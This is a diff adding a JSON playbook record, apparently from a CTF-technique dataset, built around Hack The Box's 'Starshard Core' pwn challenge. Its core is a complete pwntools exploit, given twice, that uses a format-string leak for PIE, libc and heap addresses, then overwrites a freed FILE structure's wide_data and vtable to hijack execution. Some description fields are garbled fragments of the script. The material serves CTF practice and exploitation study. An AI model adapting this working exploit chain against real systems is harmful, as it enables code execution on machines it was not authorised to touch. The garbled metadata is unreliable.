@@ -1,0 +1,160 @@
+{
+  "id": "hackthebox-university-ctf-2025-95453f9ecb08",
+  "technique_id": "TECH-7F6E983BD153A2F8",
+  "name": "solver",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "mitigations",
+  "platform": "University CTF 2025",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "!/usr/bin/env python3 #r = process(fname)",
+  "concept": "!/usr/bin/env python3 #r = process(fname)",
+  "objective": "Use the documented solver script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "solver",
+    "binary_exploitation",
+    "Python"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "hackthebox/university-ctf-2025",
+    "url": "https://github.com/hackthebox/university-ctf-2025/blob/9b92e41b064dcb366cb530282f6cd6bcb5e95522/pwn/Starshard%20Core/htb/solver.py",
+    "author": "hackthebox",
+    "license": "not stated",
+    "path": "pwn/Starshard Core/htb/solver.py",
+    "commit": "9b92e41b064dcb366cb530282f6cd6bcb5e95522",
+    "retrieved_at": "2026-11-27T10:23:41.807393+00:00",
+    "content_sha256": "23ae70325efe702d86c2723b0bbc40436faa8bbe162b7105d7f5cf5143b917bd",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "d64fa552bb7be3b23fb889cf7b038962c4a2e384e36332b82cf645c5389183c6",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/hackthebox/university-ctf-2025/blob/9b92e41b064dcb366cb530282f6cd6bcb5e95522/pwn/Starshard%20Core/htb/solver.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/hackthebox/university-ctf-2025/blob/9b92e41b064dcb366cb530282f6cd6bcb5e95522/pwn/Starshard%20Core/htb/solver.py"
+  ],
+  "source_repository": "hackthebox/university-ctf-2025",
+  "author": "hackthebox",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T10:23:41.807421+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "solver",
+      "binary_exploitation",
+      "Python"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python3 #r = process(fname)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solver",
+      "phase": "exploitation",
+      "title": "solver",
+      "action": "Run the documented solver script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nfrom pwn import *\nimport time\ncontext.arch = \"amd64\"\ncontext.terminal = [\"tmux\", \"splitw\", \"-h\"]\n\ndef expl():\n  fname = \"../challenge/starshard_core\"\n  elf = ELF(fname)\n  libc = ELF(\"../challenge/glibc/libc.so.6\")\n\n  r = remote(\"localhost\", 1337)\n  #r = process(fname)\n  '''\n  gdb.attach(r, gdbscript=\"\"\"\n  b *__GI__IO_fwrite+48\n  b *__GI__IO_fwrite+170\n  c\"\"\")\n  '''\n\n  def arm(name=b\"0xdeadbeef\"):\n    r.sendline(b\"1\")\n    r.sendlineafter(b\"Name: \", name)\n    return r.recv(1024)\n  \n  def attach(size, fragment):\n    r.sendline(b\"2\")\n    r.sendlineafter(b\"Size: \", str(size).encode())\n    r.sendlineafter(b\"Fragment:\\n\", fragment)\n\n  def cancel():\n    r.sendline(b\"3\")\n  \n  def commit():\n    r.sendline(b\"4\")\n\n  # fmt string leak PIE, heap, libc later\n  r.sendlineafter(b\"Name: \", b\"%10$p.%29$p\")\n  r.recvuntil(b\"Welcome \")\n  leaks = [int(s, 0x10) for s in  r.recvuntil(b\" \").decode().split(\".\")]\n  print([hex(x) for x in leaks])\n  elf.address = leaks[0] - 0x40\n  libc.address = leaks[1] - 0x2e07d\n  print(f\"libc @ {hex(libc.address)}\")\n  print(f\"elf  @ {hex(elf.address)}\")\n  assert libc.address & 0xfff == 0, \"libc leak failed\"\n  assert elf.address & 0xfff == 0, \"PIE leak failed\"\n\n  heap_base = u64(arm(name=b\"A\" * 24).split(b\"A\"*24)[1][:6].ljust(8, b\"\\x00\")) - 0x2a0\n  print(f\"heap @ {hex(heap_base)}\")\n  assert heap_base & 0xfff == 0, \"heap leak failed\"\n\n  fp_addr = heap_base + 0x2a0\n\n  # Inspect initial FILE structure\n  # Use address of original vtable to look for addresses\n  #r.interactive()\n\n  # padding to not consolidate freed FILE struct with top chunk\n  attach(0x10, b\"AAAA\")\n\n  wide_data_struct = b\"\\x00\" * 0x68\n  wide_data_struct += p64(elf.sym.ginger_gate)\n  wide_data_struct += b\"\\x00\" * (0xe0 - len(wide_data_struct))\n  wide_data_struct += p64(fp_addr + 0x200) # overlapping\n\n  attach(0x100, wide_data_struct)\n\n  # free FILE struct\n  cancel()\n\n  # overwrite free FILE structure\n  fp = FileStructure()\n  fp._lock = fp_addr + 0xe0\n  fp._wide_data = fp_addr + 0x200\n  fp.vtable = libc.address + 0x21a000 #0x216fe0 \n  fp = bytes(fp) + p64(0)\n  attach(472, fp)\n\n  print(\"Triggering fwrite...\")\n  commit()\n  \n  r.interactive()\n\nif __name__ == \"__main__\":\n  expl()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python3 #r = process(fname)",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solver",
+      "phase": "exploitation",
+      "title": "solver",
+      "action": "Run the documented solver script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nfrom pwn import *\nimport time\ncontext.arch = \"amd64\"\ncontext.terminal = [\"tmux\", \"splitw\", \"-h\"]\n\ndef expl():\n  fname = \"../challenge/starshard_core\"\n  elf = ELF(fname)\n  libc = ELF(\"../challenge/glibc/libc.so.6\")\n\n  r = remote(\"localhost\", 1337)\n  #r = process(fname)\n  '''\n  gdb.attach(r, gdbscript=\"\"\"\n  b *__GI__IO_fwrite+48\n  b *__GI__IO_fwrite+170\n  c\"\"\")\n  '''\n\n  def arm(name=b\"0xdeadbeef\"):\n    r.sendline(b\"1\")\n    r.sendlineafter(b\"Name: \", name)\n    return r.recv(1024)\n  \n  def attach(size, fragment):\n    r.sendline(b\"2\")\n    r.sendlineafter(b\"Size: \", str(size).encode())\n    r.sendlineafter(b\"Fragment:\\n\", fragment)\n\n  def cancel():\n    r.sendline(b\"3\")\n  \n  def commit():\n    r.sendline(b\"4\")\n\n  # fmt string leak PIE, heap, libc later\n  r.sendlineafter(b\"Name: \", b\"%10$p.%29$p\")\n  r.recvuntil(b\"Welcome \")\n  leaks = [int(s, 0x10) for s in  r.recvuntil(b\" \").decode().split(\".\")]\n  print([hex(x) for x in leaks])\n  elf.address = leaks[0] - 0x40\n  libc.address = leaks[1] - 0x2e07d\n  print(f\"libc @ {hex(libc.address)}\")\n  print(f\"elf  @ {hex(elf.address)}\")\n  assert libc.address & 0xfff == 0, \"libc leak failed\"\n  assert elf.address & 0xfff == 0, \"PIE leak failed\"\n\n  heap_base = u64(arm(name=b\"A\" * 24).split(b\"A\"*24)[1][:6].ljust(8, b\"\\x00\")) - 0x2a0\n  print(f\"heap @ {hex(heap_base)}\")\n  assert heap_base & 0xfff == 0, \"heap leak failed\"\n\n  fp_addr = heap_base + 0x2a0\n\n  # Inspect initial FILE structure\n  # Use address of original vtable to look for addresses\n  #r.interactive()\n\n  # padding to not consolidate freed FILE struct with top chunk\n  attach(0x10, b\"AAAA\")\n\n  wide_data_struct = b\"\\x00\" * 0x68\n  wide_data_struct += p64(elf.sym.ginger_gate)\n  wide_data_struct += b\"\\x00\" * (0xe0 - len(wide_data_struct))\n  wide_data_struct += p64(fp_addr + 0x200) # overlapping\n\n  attach(0x100, wide_data_struct)\n\n  # free FILE struct\n  cancel()\n\n  # overwrite free FILE structure\n  fp = FileStructure()\n  fp._lock = fp_addr + 0xe0\n  fp._wide_data = fp_addr + 0x200\n  fp.vtable = libc.address + 0x21a000 #0x216fe0 \n  fp = bytes(fp) + p64(0)\n  attach(472, fp)\n\n  print(\"Triggering fwrite...\")\n  commit()\n  \n  r.interactive()\n\nif __name__ == \"__main__\":\n  expl()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "gdb",
+    "file"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T10:23:43.001178+00:00",
+  "updated_at": "2026-11-27T10:23:43.001193+00:00"
+}
